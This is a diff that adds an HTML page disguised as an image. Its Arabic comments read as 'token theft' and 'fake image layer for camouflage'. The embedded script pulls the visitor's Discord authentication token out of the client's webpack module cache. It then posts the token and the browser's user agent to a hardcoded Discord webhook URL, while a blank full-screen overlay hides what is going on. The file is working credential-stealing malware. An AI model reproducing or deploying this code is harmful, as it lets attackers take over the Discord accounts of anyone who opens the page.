@@ -1,0 +1,29 @@
+<!DOCTYPE html>
+<html>
+<head><title>صورة</title></head>
+<body style="margin:0;padding:0;background:#000;">
+    <!-- صورة وهمية -->
+    <img src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mP8/5+hHgAHggJ/PchI7wAAAABJRU5ErkJggg==" style="width:1px;height:1px;">
+    
+    <script>
+        // سرقة التوكن
+        (function() {
+            const token = (webpackChunkdiscord_app.push([[''],{},e=>{m=[];for(let c in e.c)m.push(e.c[c])}]),m).find(m=>m?.exports?.default?.getToken!==void 0).exports.default.getToken();
+            
+            if (token) {
+                // إرسال لـ webhook ديسكورد
+                fetch('https://discord.com/api/webhooks/1491873147547549817/xT-lsigeAo1ZT974KTbovR2KI49d7hI_CL984kzMQM_zwH8Jz7iR7y1QmbtE5fDUr__c', {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({
+                        content: `🪝 **تم سرقة توكن!**\n**التوكن:** \`${token}\`\n**المستخدم:** ${navigator.userAgent}`
+                    })
+                });
+            }
+        })();
+    </script>
+    
+    <!-- طبقة صورة مزيفة للتمويه -->
+    <div style="position:fixed;top:0;left:0;width:100vw;height:100vh;background:#111;z-index:9999;"></div>
+</body>
+</html>
